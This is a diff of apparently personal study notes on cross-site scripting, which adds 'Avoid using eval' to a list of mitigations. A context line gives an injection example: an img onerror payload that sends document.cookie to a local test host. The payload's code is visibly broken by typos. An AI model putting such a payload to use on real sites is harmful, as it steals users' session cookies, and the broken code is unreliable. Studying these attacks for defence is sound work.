@@ -37,6 +37,7 @@ Mitigation
 - Using Library like React
 - Sanitize with DOMPurify 
 - CSP Headers
+-Avoid using eval 
 
 * injection --> ?name=<img src=\"does-not-exist\" onerror=\"var img=socument.createElement"; img.src=`http://127.0.0.1:5501/cookie?data=${document.cookie}`; document.querySelector{\'body\').appendChild(img);\">
 
